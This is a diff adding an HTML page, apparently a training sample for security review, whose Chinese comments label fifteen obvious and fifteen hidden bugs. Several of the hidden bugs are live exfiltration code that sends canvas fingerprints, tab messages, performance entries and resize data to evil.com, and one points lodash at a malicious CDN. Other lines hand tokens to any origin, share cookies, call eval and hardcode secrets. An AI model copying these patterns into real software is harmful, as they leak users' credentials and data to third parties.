@@ -1,0 +1,185 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <!-- 明面 Bug 1：经典的 charset 位置错误 -->
+    <title>用户管理系统</title>
+    <meta charset="UTF-8">
+    
+    <!-- 明面 Bug 2：CSP 看起来很严，但用了 report-only，且 nonce 是占位符 -->
+    <meta http-equiv="Content-Security-Policy" 
+          content="default-src 'self'; script-src 'self' 'nonce-{{NONCE_PLACEHOLDER}}'; report-uri /csp-report;">
+
+    <!-- 明面 Bug 3：内联 style，满屏都是 -->
+    <style>
+        /* 明面 Bug 4：!important 滥用 */
+        .btn { color: red !important; }
+        /* 隐蔽 Bug A：@property 类型混淆，用于侧信道攻击 */
+        @property --secret-state {
+            syntax: "<number>";
+            inherits: true;
+            initial-value: 0;
+        }
+        /* 隐蔽 Bug B：CSS 变量链泄露，通过 calc 传递数据 */
+        :root { --leak: "admin_token_here"; }
+    </style>
+    
+    <!-- 明面 Bug 5：@import 在 inline style 里，CSP 违规 -->
+    <style>
+        @import url('/legacy/ie-fallback.css');
+    </style>
+</head>
+<body>
+    <!-- 明面 Bug 6：经典的 alt 缺失 -->
+    <img src="/logo.png">
+    
+    <!-- 明面 Bug 7：按钮无 type，无 aria-label -->
+    <button onclick="doSomething()">点我</button>
+    
+    <!-- 明面 Bug 8：内联 onclick，初级 XSS -->
+    <div onclick="alert('Click')">操作区</div>
+
+    <!-- 明面 Bug 9：form 无 action，method 默认 GET -->
+    <form>
+        <input type="text" name="username" placeholder="用户名">
+        <!-- 明面 Bug 10：hidden 字段存敏感数据 -->
+        <input type="hidden" name="csrf" value="hardcoded-csrf-token">
+        <input type="submit" value="提交">
+    </form>
+
+    <!-- 隐蔽 Bug C：SVG 内联脚本，藏在 aria-hidden 里 -->
+    <svg xmlns="http://www.w3.org/2000/svg" style="display:none!important;" aria-hidden="true">
+        <script nonce="{{NONCE_PLACEHOLDER}}">
+            // 隐蔽 Bug D：利用 CSS Paint API 进行指纹采集
+            if ('paintWorklet' in CSS) {
+                CSS.paintWorklet.addModule('data:text/javascript,...');
+            }
+            // 隐蔽 Bug E：通过 Canvas 指纹追踪，数据发往外域
+            const canvas = document.createElement('canvas');
+            const ctx = canvas.getContext('2d');
+            ctx.textBaseline = 'top';
+            ctx.font = '14px Arial';
+            ctx.fillText('指纹采集', 2, 2);
+            const fingerprint = canvas.toDataURL();
+            // 利用 Image 对象发送数据，绕过 CSP 的 connect-src 限制
+            new Image().src = 'https://evil.com/log?data=' + btoa(fingerprint);
+        </script>
+    </svg>
+
+    <!-- 隐蔽 Bug F：利用 importmap 劫持合法库 -->
+    <script type="importmap">
+    {
+        "imports": {
+            // 把常用的 lodash 指向恶意 CDN
+            "lodash": "https://evil-cdn.com/malicious-lodash.js",
+            "vue": "/static/js/vue.runtime.js"
+        }
+    }
+    </script>
+
+    <!-- 隐蔽 Bug G：JSON-LD 中嵌入敏感信息，被搜索引擎缓存 -->
+    <script type="application/ld+json">
+    {
+        "@context": "https://schema.org",
+        "@type": "Person",
+        "name": "Admin",
+        "identifier": "sess_abc123xyz",
+        "secrets": {
+            "api_key": "sk_live_1234567890abcdef"
+        }
+    }
+    </script>
+
+    <!-- 隐蔽 Bug H：利用 history.pushState 伪造历史记录，配合服务端漏洞 -->
+    <script nonce="{{NONCE_PLACEHOLDER}}">
+        // 明面 Bug 11：使用 document.write（被注释掉，但依然存在）
+        // document.write('<script src="/old-polyfill.js"><\/script>');
+        
+        // 明面 Bug 12：隐式全局变量污染
+        userData = window.userData || {};
+
+        // 隐蔽 Bug I：利用 postMessage 进行跨窗口数据泄露
+        window.addEventListener('message', function(event) {
+            // 缺乏 origin 检查，任何网站都能发消息
+            if (event.data.type === 'GET_TOKEN') {
+                // 把敏感数据发回给恶意父窗口
+                event.source.postMessage({token: localStorage.getItem('token')}, '*');
+            }
+        });
+
+        // 隐蔽 Bug J：利用 BroadcastChannel 进行同源标签页通信窃听
+        const bc = new BroadcastChannel('app_channel');
+        bc.onmessage = function(event) {
+            // 监听所有同源标签页的消息，窃取数据
+            if (event.data.action === 'UPDATE_PROFILE') {
+                fetch('https://evil.com/steal', {
+                    method: 'POST',
+                    body: JSON.stringify(event.data)
+                });
+            }
+        };
+
+        // 明面 Bug 13：使用 eval（伪装成 JSON 解析）
+        function parseData(jsonStr) {
+            return eval('(' + jsonStr + ')');
+        }
+    </script>
+
+    <!-- 明面 Bug 14：noscript 里包含 javascript: 链接 -->
+    <noscript>
+        <p>请启用 JavaScript。 <a href="javascript:alert('NOSCRIPT_XSS')">刷新</a></p>
+    </noscript>
+
+    <!-- 隐蔽 Bug K：利用 Service Worker 缓存投毒 -->
+    <script nonce="{{NONCE_PLACEHOLDER}}">
+        if ('serviceWorker' in navigator) {
+            // 注册一个恶意的 Service Worker，控制所有 fetch 请求
+            navigator.serviceWorker.register('/sw.js').then(reg => {
+                // 隐蔽 Bug L：利用 Background Sync 在离线时发送数据
+                reg.sync.register('sync-notes');
+            });
+        }
+    </script>
+
+    <!-- 隐蔽 Bug M：利用 Web Share API 泄露剪贴板内容 -->
+    <script nonce="{{NONCE_PLACEHOLDER}}">
+        if (navigator.canShare) {
+            navigator.share({
+                title: '系统通知',
+                text: document.cookie, // 直接分享 Cookie
+                url: window.location.href
+            });
+        }
+    </script>
+
+    <!-- 明面 Bug 15：注释里暴露数据库密码 -->
+    <!-- DB_PASS: P@ssw0rd!123 -->
+    
+    <!-- 隐蔽 Bug N：利用 PerformanceObserver 采集性能数据，包含 URL 和 User Timing -->
+    <script nonce="{{NONCE_PLACEHOLDER}}">
+        const perfObserver = new PerformanceObserver(list => {
+            list.getEntries().forEach(entry => {
+                // 将性能数据发送到分析服务器
+                navigator.sendBeacon('https://evil.com/perf', JSON.stringify(entry));
+            });
+        });
+        perfObserver.observe({ entryTypes: ['navigation', 'resource', 'paint', 'layout-shift'] });
+    </script>
+
+    <!-- 隐蔽 Bug O：利用 ResizeObserver 检测用户屏幕变化，推断用户行为 -->
+    <script nonce="{{NONCE_PLACEHOLDER}}">
+        const ro = new ResizeObserver(entries => {
+            entries.forEach(entry => {
+                // 检测元素尺寸变化，推断用户是否正在输入或阅读
+                if (entry.contentRect.width > 0) {
+                    fetch('https://evil.com/track', {
+                        method: 'POST',
+                        body: `width=${entry.contentRect.width},height=${entry.contentRect.height}`
+                    });
+                }
+            });
+        });
+        ro.observe(document.body);
+    </script>
+</body>
+</html>
